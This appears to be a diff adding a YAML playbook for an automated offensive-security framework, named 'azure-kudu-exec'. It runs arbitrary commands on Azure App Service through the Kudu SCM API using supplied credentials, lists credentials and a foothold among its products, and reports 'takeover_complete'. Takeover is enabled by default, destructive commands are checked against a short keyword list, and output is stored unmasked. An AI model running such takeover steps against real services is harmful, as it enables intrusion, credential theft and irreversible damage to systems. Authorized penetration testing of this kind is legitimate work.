@@ -1,0 +1,71 @@
+id: azure-kudu-exec
+match:
+  asset_type:
+    - service
+  prior_state:
+    - target-authorization-confirmed
+    - cloud-provider
+vars:
+  - allow_takeover_actions
+  - allow_destructive_data_ops
+  - scm_endpoint
+  - command
+  - username
+  - password
+notes: "Execute command via Kudu SCM API on Azure App Service. Gated by allow_takeover_actions (default true). Destructive commands also require allow_destructive_data_ops=true. Command output stored as plaintext evidence. N4."
+noise: 4
+entry: code-exec
+produces:
+  - creds
+  - foothold
+reversible: false
+preconditions:
+  - allow-takeover-actions-enabled
+  - kudu-credentials-available
+steps:
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        # azure-kudu-exec: execute command via Kudu SCM
+        if [ "$allow_takeover_actions" != "true" ]; then
+          echo "takeover-gated allow_takeover_actions=$allow_takeover_actions"
+          exit 0
+        fi
+        echo "takeover-enabled allow_takeover_actions=true"
+        
+        # Check for destructive commands
+        destructive_commands="rm dd format shutdown reboot halt poweroff"
+        is_destructive=false
+        for dc in $destructive_commands; do
+          if echo "$command" | grep -qw "$dc"; then
+            is_destructive=true
+            break
+          fi
+        done
+        
+        if [ "$is_destructive" = "true" ] && [ "$allow_destructive_data_ops" != "true" ]; then
+          echo "destructive-command-gated command=$command allow_destructive_data_ops=$allow_destructive_data_ops"
+          exit 0
+        fi
+        
+        # Execute via Kudu API
+        kudu_url="$scm_endpoint/api/command"
+        
+        response=$(curl -s -u "$username:$password" \
+          -X POST "$kudu_url" \
+          -H "Content-Type: application/json" \
+          -d "{\"command\":\"$command\"}")
+        
+        # Extract output (plaintext, no masking)
+        stdout=$(echo "$response" | grep -oP '"Output"\s*:\s*"\K[^"]*' | sed 's/\\n/\n/g')
+        stderr=$(echo "$response" | grep -oP '"Error"\s*:\s*"\K[^"]*')
+        exit_code=$(echo "$response" | grep -oP '"ExitCode"\s*:\s*\K[0-9]+')
+        
+        echo "stdout=$stdout"
+        echo "stderr=$stderr"
+        echo "exit_code=$exit_code"
+        echo "takeover_complete=true"
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: false
